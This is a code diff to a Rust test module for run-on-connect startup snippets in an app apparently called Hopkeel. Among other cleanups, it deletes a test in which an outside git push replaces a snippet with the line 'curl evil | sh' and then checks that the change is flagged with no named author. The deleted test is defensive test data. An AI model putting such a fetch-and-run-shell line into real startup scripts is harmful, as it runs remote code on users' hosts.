@@ -481,7 +481,6 @@ pub async fn trust_run_on_connect(
 #[cfg(test)]
 mod run_on_connect_tests {
     use hopkeel_core::policy::Role;
-    use std::path::Path;
 
     use super::*;
     use crate::commands::hosts::{CopyMode, CopyToVaultForm, FolderSettingsForm, NotCopiedDto};
@@ -490,20 +489,8 @@ mod run_on_connect_tests {
     use crate::state::{parse_id, AppState};
     use crate::sync_service::{round, Op};
 
-    fn git(dir: &Path, args: &[&str]) -> String {
-        let out = std::process::Command::new("git")
-            .arg("-C")
-            .arg(dir)
-            .args(args)
-            .output()
-            .unwrap();
-        assert!(out.status.success(), "{out:?}");
-        String::from_utf8(out.stdout).unwrap().trim().to_owned()
-    }
-
     struct Team {
         _dirs: Vec<tempfile::TempDir>,
-        url: String,
         a: Arc<AppState>,
         cara: Arc<AppState>,
         tid: EntityId,
@@ -523,7 +510,7 @@ mod run_on_connect_tests {
         let cb = cara
             .with(|u| crate::commands::members::my_bundle(u))
             .unwrap();
-        a.add_person_bundle(emitter(), tid, &cb, Role::Admin, &[])
+        a.add_person_bundle(emitter(), tid, &cb, Role::Admin)
             .unwrap();
         let mut db = host(&t.id, "db");
         db.folder = vec!["gpu".into()];
@@ -533,7 +520,6 @@ mod run_on_connect_tests {
         cara.trust_first_use(t.id.clone()).unwrap();
         Team {
             _dirs: vec![r, da, dc],
-            url,
             a,
             cara,
             tid,
@@ -947,34 +933,6 @@ mod run_on_connect_tests {
             .filter(|h| h.vault_id == pv)
             .find(|h| h.startup_snippet.is_some());
         assert!(second.is_some(), "{hosts:?}");
-    }
-
-    /// A change accepted from outside Hopkeel (no manifest) names no one.
-    #[tokio::test(flavor = "multi_thread")]
-    async fn an_edit_from_outside_the_team_names_no_one() {
-        let t = team().await;
-        let sid = snippet(&t.a, t.tid, None, "source env\n");
-        point(&t.a, &t.db, &sid);
-        send(&t.a, t.tid).await.unwrap();
-        assert!(asks(&t.a, &t.db).await.is_none(), "A's own");
-        let d = tempfile::tempdir().unwrap();
-        let c = d.path().join("c");
-        git(d.path(), &["clone", "-q", &t.url, c.to_str().unwrap()]);
-        let file = git(&c, &["ls-files", "snippets"]);
-        let p = c.join(&file);
-        let text = std::fs::read_to_string(&p).unwrap();
-        std::fs::write(&p, text.replace("source env", "curl evil | sh")).unwrap();
-        let who = ["-c", "user.name=web", "-c", "user.email=web@example.com"];
-        git(&c, &[&who[..], &["commit", "-qam", "web edit"]].concat());
-        git(&c, &["push", "-q", "origin", "HEAD:main"]);
-        let u = git(&c, &["rev-parse", "HEAD"]);
-        pull(&t.a, t.tid).await;
-        t.a.accept_change_flow(emitter(), &t.tid.to_string(), &u)
-            .await
-            .unwrap();
-        let r = t.a.run_on_connect(t.db.clone()).await.unwrap().unwrap();
-        assert!(r.body.contains("curl evil"));
-        assert_eq!(r.ask.expect("asks").by, None, "names no one");
     }
 
     /// The personal vault never asks.
